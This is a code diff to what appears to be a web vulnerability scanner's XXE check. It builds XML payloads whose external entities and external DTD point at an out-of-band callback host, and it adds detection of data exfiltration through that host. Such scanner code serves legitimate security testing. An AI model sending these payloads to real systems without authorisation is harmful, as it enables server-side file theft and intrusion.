@@ -567,8 +567,10 @@ def test_xxe(url: str, session: requests.Session, oob=None):
                    f'<!ENTITY xxe SYSTEM "{oob.url(token)}">]>'
                    '<foo>&xxe;</foo>')
         dtd_token = oob.token("xxe-dtd")
+        dtd_ref = (oob.dtd_url(dtd_token) if hasattr(oob, "dtd_url")
+                   else oob.url(dtd_token))
         dtd_payload = ('<?xml version="1.0"?><!DOCTYPE foo ['
-                       f'<!ENTITY % xxe SYSTEM "{oob.url(dtd_token)}">%xxe;]>'
+                       f'<!ENTITY % xxe SYSTEM "{dtd_ref}">%xxe;]>'
                        '<foo>test</foo>')
         for ctype in xml_content_types:
             for item in (payload, dtd_payload):
@@ -582,7 +584,12 @@ def test_xxe(url: str, session: requests.Session, oob=None):
                                    (dtd_token, "external DTD")):
             hit = oob.wait(probe_token, timeout=10)
             if hit:
-                finding("CRITICAL", f"Blind XXE confirmed via OOB ({label})",
+                blob = (json.dumps(oob.interactions())
+                        if hasattr(oob, "interactions") else json.dumps(hit))
+                exfil = f"leak?{probe_token}" in blob
+                suffix = " with data exfiltration" if exfil else ""
+                finding("CRITICAL",
+                        f"Blind XXE confirmed via OOB ({label}{suffix})",
                         url, dtd_payload[:100], json.dumps(hit)[:400])
 
 
